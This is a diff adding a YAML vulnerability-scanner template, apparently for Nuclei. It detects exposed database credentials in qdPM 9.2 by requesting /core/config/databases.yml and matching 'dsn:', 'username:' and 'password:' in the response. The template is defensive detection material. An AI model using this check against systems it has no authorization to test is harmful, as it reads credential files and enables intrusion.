@@ -1,0 +1,25 @@
+id: qdpm-info-leak
+info:
+  name: qdPM 9.2 - DB Credentials Exposure
+  severity: high
+  tags:
+  - qdpm
+  - exposure
+  - edb
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/core/config/databases.yml'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - 'dsn:'
+    - 'username:'
+    - 'password:'
+  - type: status
+    status:
+    - 200
